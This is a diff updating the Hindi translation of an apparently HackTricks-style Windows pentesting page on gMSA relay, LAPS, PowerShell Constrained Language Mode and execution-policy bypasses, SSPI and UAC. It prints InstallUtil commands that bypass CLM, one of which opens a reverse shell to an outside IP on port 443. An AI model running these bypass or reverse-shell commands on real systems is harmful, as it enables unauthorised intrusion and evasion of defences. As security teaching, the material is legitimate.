-साथ ही, **gMSA** का **password** **पढ़ने** के लिए **NTLM relay attack** करने का तरीका जानने हेतु यह [वेब पेज](https://cube0x0.github.io/Relaying-for-gMSA/) देखें।<sup>[[3]](#references)</sup>
+साथ ही, [यह वेब पेज](https://cube0x0.github.io/Relaying-for-gMSA/) भी देखें, जिसमें **NTLM रिले हमला** करके **पढ़ने** के लिए **पासवर्ड** , **gMSA** का।<sup>[[3]](#references)</sup>
 
 ## LAPS
 
-Enumeration के दौरान **legacy Microsoft LAPS** और native **Windows LAPS** implementation में अंतर पहचानें। Windows LAPS, 11 अप्रैल 2023 के Windows updates में आया था और managed local administrator password का backup **Windows Server Active Directory** या **Microsoft Entra ID** में रख सकता है। AD-backed deployments में यह passwords को encrypt भी कर सकता है, encrypted password history बनाए रख सकता है और domain controller का DSRM password manage कर सकता है। Downloadable legacy MSI नए Windows versions पर deprecated है, हालांकि Windows LAPS legacy-emulation mode में काम कर सकता है।<sup>[[6]](#references)</sup>
+गणना करते समय **विरासती Microsoft LAPS** और मूल **Windows LAPS** कार्यान्वयन के बीच अंतर पहचानें। Windows LAPS, 11 अप्रैल 2023 के Windows अपडेट में जारी किया गया था और यह प्रबंधित स्थानीय व्यवस्थापक पासवर्ड का बैकअप **Windows Server Active Directory** या **Microsoft Entra ID** में रख सकता है। AD-आधारित परिनियोजनों में यह अतिरिक्त रूप से पासवर्ड एन्क्रिप्ट कर सकता है, एन्क्रिप्ट किए गए पासवर्ड का इतिहास बनाए रख सकता है और डोमेन नियंत्रक का DSRM पासवर्ड प्रबंधित कर सकता है। डाउनलोड किया जा सकने वाला विरासती MSI नए Windows संस्करणों में अप्रचलित है, हालाँकि Windows LAPS विरासती-अनुकरण मोड में काम कर सकता है।<sup>[[6]](#references)</sup>
 
-चूँकि legacy Microsoft LAPS और Windows LAPS अलग-अलग implementations हैं, इसलिए attribute- या cmdlet-specific attacks लागू करने से पहले पता करें कि इनमें से कौन-सा deployed है। यहाँ उन प्रक्रियाओं को दोहराने के बजाय, linked page discovery, ACL enumeration, retrieval, expiration manipulation और offline recovery के बारे में जानकारी देता है।<sup>[[6]](#references)</sup>
+क्योंकि legacy Microsoft LAPS और Windows LAPS अलग-अलग कार्यान्वयन हैं, इसलिए विशेषता या cmdlet-विशिष्ट हमले लागू करने से पहले पता करें कि कौन-सा इस्तेमाल किया गया है। लिंक किया गया पृष्ठ इन प्रक्रियाओं को यहाँ दोहराए बिना खोज, ACL गणना, पुनर्प्राप्ति, समाप्ति में बदलाव और ऑफ़लाइन रिकवरी को कवर करता है।<sup>[[6]](#references)</sup>
 
 {{#ref}}
 active-directory-methodology/laps.md
 {{#endref}}
 
-## PS Constrained Language Mode
+## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>PS सीमित भाषा मोड
 
-PowerShell [**Constrained Language Mode**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) PowerShell को प्रभावी ढंग से इस्तेमाल करने के लिए ज़रूरी कई features को **lock down करता है**—जैसे COM objects को block करना, केवल approved .NET types की अनुमति देना, XAML-based workflows और PowerShell classes को रोकना, आदि।
+PowerShell [**सीमित भाषा मोड**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **कई ऐसी सुविधाओं को लॉक कर देता है** जो PowerShell का प्रभावी ढंग से उपयोग करने के लिए आवश्यक हैं, जैसे COM ऑब्जेक्ट को ब्लॉक करना, केवल अनुमोदित .NET प्रकारों की अनुमति देना, XAML-आधारित वर्कफ़्लो, PowerShell क्लास और अन्य सुविधाएँ।
 
-### **जाँचें**
+### <span class="translation-source-anchor" id="check-2"></span>**जाँचें**
 
 ```bash
 $ExecutionContext.SessionState.LanguageMode
 #Values could be: FullLanguage or ConstrainedLanguage
 ```
 
-### Bypass
+### <span class="translation-source-anchor" id="bypass-1"></span>बायपास
 
-`powershell.exe -Version 2` केवल उन hosts पर legacy downgrade था जिनमें optional PowerShell 2 engine installed था। इसे updated Windows 11 24H2 या Windows Server 2025 में शामिल नहीं किया गया है; इसे मौजूदा CLM bypass न मानें।<sup>[[17]](#references)</sup> Application control के तहत, PowerShell untrusted code को Constrained Language में चलाता है, जबकि policy-trusted scripts Full Language में चल सकती हैं।<sup>[[18]](#references)</sup>
+`powershell.exe -Version 2` केवल उन होस्ट पर पुराना संस्करण अपनाने का तरीका था जिनमें वैकल्पिक PowerShell 2 इंजन इंस्टॉल था। यह अपडेट किए गए Windows 11 24H2 या Windows Server 2025 में अब शामिल नहीं है; इसे मौजूदा CLM बायपास न मानें।<sup>[[17]](#references)</sup> ऐप्लिकेशन नियंत्रण के अंतर्गत, PowerShell अविश्वसनीय कोड को सीमित भाषा में चलाता है, जबकि नीति-विश्वसनीय स्क्रिप्ट पूर्ण भाषा में चल सकती हैं।<sup>[[18]](#references)</sup>
 
-पुरानी configurations के लिए, आप [**PSByPassCLM**](https://github.com/padovah4ck/PSByPassCLM) का उपयोग कर सकते हैं।\
-**इसे compile करने के लिए, आपको** **एक Reference जोड़ना** _**Add a Reference**_ -> _Browse_ ->_Browse_ -> `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` जोड़ना और **project को .Net4.5 में बदलना पड़ सकता है**।
+पुराने कॉन्फ़िगरेशन के लिए, आप [**PSByPassCLM**](https://github.com/padovah4ck/PSByPassCLM) इस्तेमाल कर सकते हैं।\
+इसे संकलित करने के लिए आपको शायद **संदर्भ जोड़ना** **होगा** _**एक संदर्भ जोड़ें**_ -> _ब्राउज़ करें_ ->_ब्राउज़ करें_ -> जोड़ें `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` और **प्रोजेक्ट को .Net4.5 में बदलें**।
 
-#### Direct bypass:
+#### <span class="translation-source-anchor" id="direct-bypass"></span>सीधा बायपास:
 
 ```bash
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /U c:\temp\psby.exe
 ```
 
-#### Reverse shell:
+#### <span class="translation-source-anchor" id="reverse-shell"></span>रिवर्स शेल:
 
 ```bash
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /revshell=true /rhost=10.10.13.206 /rport=443 /U c:\temp\psby.exe
 ```
 
-आप किसी भी process में **Powershell** code **execute** करने और constrained mode को bypass करने के लिए [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) या [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) का उपयोग कर सकते हैं। अधिक जानकारी के लिए देखें: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-constrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-constrained-language-mode)।<sup>[[1]](#references)</sup>
+आप किसी भी प्रक्रिया में Powershell कोड **चलाने** और सीमित मोड को बायपास करने के लिए [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) या [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) इस्तेमाल कर सकते हैं। अधिक जानकारी के लिए देखें: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)।<sup>[[1]](#references)</sup>
 
-## PS Execution Policy
+## <span class="translation-source-anchor" id="ps-execution-policy"></span>PS निष्पादन नीति
 
-डिफ़ॉल्ट रूप से यह **restricted** पर सेट होता है। इस policy को bypass करने के मुख्य तरीके:<sup>[[4]](#references)</sup>
+डिफ़ॉल्ट रूप से यह **प्रतिबंधित.** पर सेट होती है। इस नीति को बायपास करने के मुख्य तरीके:<sup>[[4]](#references)</sup>
 
 ```bash
 1º Just copy and paste inside the interactive PS console
@@ -262,32 +262,32 @@ Powershell -command "Write-Host 'My voice is my passport, verify me.'"
 $command = "Write-Host 'My voice is my passport, verify me.'" $bytes = [System.Text.Encoding]::Unicode.GetBytes($command) $encodedCommand = [Convert]::ToBase64String($bytes) powershell.exe -EncodedCommand $encodedCommand
 ```
 
-और जानकारी [यहाँ](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)<sup>[[4]](#references)</sup> मिल सकती है।
+और जानकारी [यहाँ](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/) मिल सकती है<sup>[[4]](#references)</sup>
 
-## Security Support Provider Interface (SSPI)
+## <span class="translation-source-anchor" id="security-support-provider-interface-sspi"></span>सिक्योरिटी सपोर्ट प्रोवाइडर इंटरफ़ेस (SSPI)
 
-यह एक API है जिसका उपयोग users को authenticate करने के लिए किया जा सकता है।
+यह उपयोगकर्ताओं को प्रमाणित करने के लिए इस्तेमाल किया जा सकने वाला API है।
 
-SSPI उन दो machines के लिए उपयुक्त protocol खोजने का काम करेगा जो आपस में communicate करना चाहती हैं। इसके लिए पसंदीदा तरीका Kerberos है। इसके बाद SSPI तय करेगा कि कौन-सा authentication protocol इस्तेमाल किया जाएगा। इन authentication protocols को Security Support Provider (SSP) कहा जाता है। ये हर Windows machine में DLL के रूप में मौजूद होते हैं, और communicate करने के लिए दोनों machines को एक ही SSP support करना होगा।
+SSPI उन दो मशीनों के लिए उपयुक्त प्रोटोकॉल खोजने का काम करता है जो संचार करना चाहती हैं। इसके लिए Kerberos पसंदीदा तरीका है। फिर SSPI तय करेगा कि कौन-सा प्रमाणीकरण प्रोटोकॉल इस्तेमाल किया जाएगा; इन प्रमाणीकरण प्रोटोकॉल को सिक्योरिटी सपोर्ट प्रोवाइडर (SSP) कहा जाता है, ये प्रत्येक Windows मशीन में DLL के रूप में मौजूद होते हैं और संचार करने के लिए दोनों मशीनों को एक ही SSP का समर्थन करना चाहिए।
 
-### मुख्य SSPs
+### <span class="translation-source-anchor" id="main-ssps"></span>मुख्य SSPs
 
 - **Kerberos**: पसंदीदा विकल्प
   - %windir%\Windows\System32\kerberos.dll
-- **NTLMv1** और **NTLMv2**: Compatibility के लिए
+- **NTLMv1** और **NTLMv2**: संगतता के कारण
   - %windir%\Windows\System32\msv1_0.dll
-- **Digest**: Web servers और LDAP के लिए, password MD5 hash के रूप में
+- **Digest**: वेब सर्वर और LDAP, MD5 हैश के रूप में पासवर्ड
   - %windir%\Windows\System32\Wdigest.dll
-- **Schannel**: SSL और TLS के लिए
+- **Schannel**: SSL और TLS
   - %windir%\Windows\System32\Schannel.dll
-- **Negotiate**: इस्तेमाल किए जाने वाले protocol (Kerberos या NTLM) पर बातचीत करने के लिए। Kerberos default विकल्प है।
+- **Negotiate**: इसका उपयोग इस्तेमाल किए जाने वाले प्रोटोकॉल (Kerberos या NTLM; डिफ़ॉल्ट Kerberos है) पर बातचीत करने के लिए किया जाता है
   - %windir%\Windows\System32\lsasrv.dll
 
-#### बातचीत में कई methods या सिर्फ़ एक method दिया जा सकता है।
+#### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>बातचीत में कई तरीके या केवल एक तरीका प्रस्तावित किया जा सकता है।
 
-## UAC - User Account Control
+## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - उपयोगकर्ता खाता नियंत्रण
 
-[User Account Control (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) एक feature है, जो **elevated activities के लिए consent prompt** दिखाता है।
+[उपयोगकर्ता खाता नियंत्रण (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) एक ऐसी सुविधा है जो **उच्च विशेषाधिकार वाली गतिविधियों के लिए सहमति का संकेत** देती है।
 
 {{#ref}}
 authentication-credentials-uac-and-efs/uac-user-account-control.md
@@ -298,24 +298,24 @@ authentication-credentials-uac-and-efs/uac-user-account-control.md
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [AppLocker और PowerShell constrained language mode को bypass करना](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)
-- [2] [तरीका ~ EFS files को decrypt करना](https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files)
-- [3] [gMSA के लिए relaying](https://cube0x0.github.io/Relaying-for-gMSA/)
-- [4] [PowerShell Execution Policy को bypass करने के 15 तरीके](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)
-- [5] [AppLocker Windows PowerShell cmdlets का उपयोग करना](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/use-the-applocker-windows-powershell-cmdlets)
-- [6] [Windows LAPS का परिचय](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview)
-- [7] [AppLocker rules के साथ काम करना](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/working-with-applocker-rules)
-- [8] [AppLocker के साथ Event Viewer का उपयोग करना](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/using-event-viewer-with-applocker)
-- [9] [AppLocker processes और interactions](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/applocker-processes-and-interactions)
-- [10] [File streams (local file systems)](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams)
-- [11] [Cipher command](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cipher)
-- [12] [Certutil command](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/certutil)
-- [13] [Recovery agent EFS private key का backup लेना](https://learn.microsoft.com/en-us/troubleshoot/windows-server/certificates-and-public-key-infrastructure-pki/back-up-recovery-agent-efs-private-key)
+- [1] [AppLocker को बायपास करना और PowerShell के प्रतिबंधित भाषा मोड को दरकिनार करना](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)
+- [2] [कैसे करें ~ EFS फ़ाइलों को डिक्रिप्ट करना](https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files)
+- [3] [gMSA के लिए रिले करना](https://cube0x0.github.io/Relaying-for-gMSA/)
+- [4] [PowerShell निष्पादन नीति को बायपास करने के 15 तरीके](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)
+- [5] [AppLocker Windows PowerShell cmdlets का उपयोग करें](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/use-the-applocker-windows-powershell-cmdlets)
+- [6] [Windows LAPS का अवलोकन](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview)
+- [7] [AppLocker नियमों के साथ काम करना](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/working-with-applocker-rules)
+- [8] [AppLocker के साथ इवेंट व्यूअर का उपयोग करना](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/using-event-viewer-with-applocker)
+- [9] [AppLocker प्रक्रियाएँ और अंतःक्रियाएँ](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/applocker-processes-and-interactions)
+- [10] [फ़ाइल स्ट्रीम (स्थानीय फ़ाइल सिस्टम)](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams)
+- [11] [Cipher कमांड](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cipher)
+- [12] [Certutil कमांड](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/certutil)
+- [13] [रिकवरी एजेंट की EFS निजी कुंजी का बैकअप लें](https://learn.microsoft.com/en-us/troubleshoot/windows-server/certificates-and-public-key-infrastructure-pki/back-up-recovery-agent-efs-private-key)
 - [14] [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e)
-- [15] [ms-DS-GroupMSAMembership attribute](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
-- [16] [Secure group managed service accounts](https://learn.microsoft.com/en-us/entra/architecture/service-accounts-group-managed)
-- [17] [Windows client से हटाए गए features](https://learn.microsoft.com/en-us/windows/whats-new/removed-features)
-- [18] [PowerShell को secure करने के लिए App Control का उपयोग करना](https://learn.microsoft.com/en-us/powershell/scripting/security/app-control/application-control)
-- [19] [Event 4693 और DPAPI master keys](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4693)
+- [15] [ms-DS-GroupMSAMembership विशेषता](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
+- [16] [सुरक्षित समूह प्रबंधित सेवा खाते](https://learn.microsoft.com/en-us/entra/architecture/service-accounts-group-managed)
+- [17] [Windows क्लाइंट से हटाई गई सुविधाएँ](https://learn.microsoft.com/en-us/windows/whats-new/removed-features)
+- [18] [PowerShell को सुरक्षित करने के लिए App Control का उपयोग करें](https://learn.microsoft.com/en-us/powershell/scripting/security/app-control/application-control)
+- [19] [इवेंट 4693 और DPAPI मास्टर कुंजियाँ](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4693)
 - [20] [msDS-ManagedPassword का निर्माण](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/9cd2fc5e-7305-4fb8-b233-2a60bc3eec68)
 {{#include ../banners/hacktricks-training.md}}
